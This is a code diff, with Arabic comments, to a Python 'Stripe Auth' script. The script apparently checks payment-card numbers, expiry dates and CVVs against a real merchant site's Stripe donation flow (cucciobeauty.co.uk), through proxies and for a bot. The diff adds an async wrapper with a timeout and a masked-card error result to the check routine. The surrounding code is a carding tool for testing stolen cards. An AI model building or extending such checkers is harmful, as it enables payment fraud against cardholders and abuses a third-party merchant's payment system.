@@ -1,7 +1,7 @@
 """
 stripe_auth.py — نسخة أصلية 100% من كود Stripe Auth (cucciobeauty.co.uk).
 تحتوي: colorama, Spinner, Counter, validate_proxy, request_with_retry, donate.
-مضافة فقط: class StripeAuth (غلاف async) + دالة parse_card للبوت.
+مضافة فقط: class StripeAuth (غلاف async) + parse_card + mask.
 """
 import os, time, requests, random, uuid
 import secrets
@@ -10,6 +10,7 @@ import sys
 import threading
 import io
 import contextlib
+import asyncio
 from datetime import datetime
 from colorama import Fore, Style, init
 from urllib.parse import quote, unquote, urlencode
@@ -667,8 +668,23 @@ class StripeAuth:
     """غلاف async حول donate الأصلي — يلتقط stdout."""
 
     async def check(self, cc, mm, yy, cvv, proxy=None, log=None):
-        return await asyncio.to_thread(
-            self._run, cc, mm, yy, cvv, proxy, log)
+        """async wrapper — ينفذ الفحص في thread مع timeout صارم."""
+        try:
+            return await asyncio.wait_for(
+                asyncio.to_thread(self._run, cc, mm, yy, cvv, proxy, log),
+                timeout=150.0
+            )
+        except asyncio.TimeoutError:
+            return {
+                "status": "ERROR",
+                "card": mask(cc),
+                "message": "انتهت المهلة (150s)",
+                "price": None,
+                "order": None,
+                "elapsed": 150,
+                "proxy": proxy or "direct",
+                "site": "cucciobeauty.co.uk",
+            }
 
     def _run(self, cc, mm, yy, cvv, proxy, log):
         card = {"cc": cc, "mm": mm, "yy": yy, "cvv": cvv}
